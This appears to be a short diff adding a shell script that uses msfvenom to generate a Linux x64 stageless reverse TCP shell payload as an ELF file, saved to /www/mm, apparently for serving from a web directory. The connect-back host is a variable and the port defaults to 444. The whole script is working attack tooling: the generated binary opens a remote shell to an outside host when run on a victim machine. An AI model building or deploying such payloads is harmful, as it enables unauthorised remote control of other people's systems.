@@ -1,0 +1,9 @@
+# description: msfvenom Linux x64 stageless reverse TCP shell as elf under /www/mm
+LPORT="${lport:-444}"
+OUTDIR='/www/mm'
+OUTFILE="mm.elf"
+msfvenom -p linux/x64/shell_reverse_tcp \
+  LHOST="${lhost}" \
+  LPORT=${LPORT} \
+  -f elf \
+  -o "${OUTDIR}/${OUTFILE}"
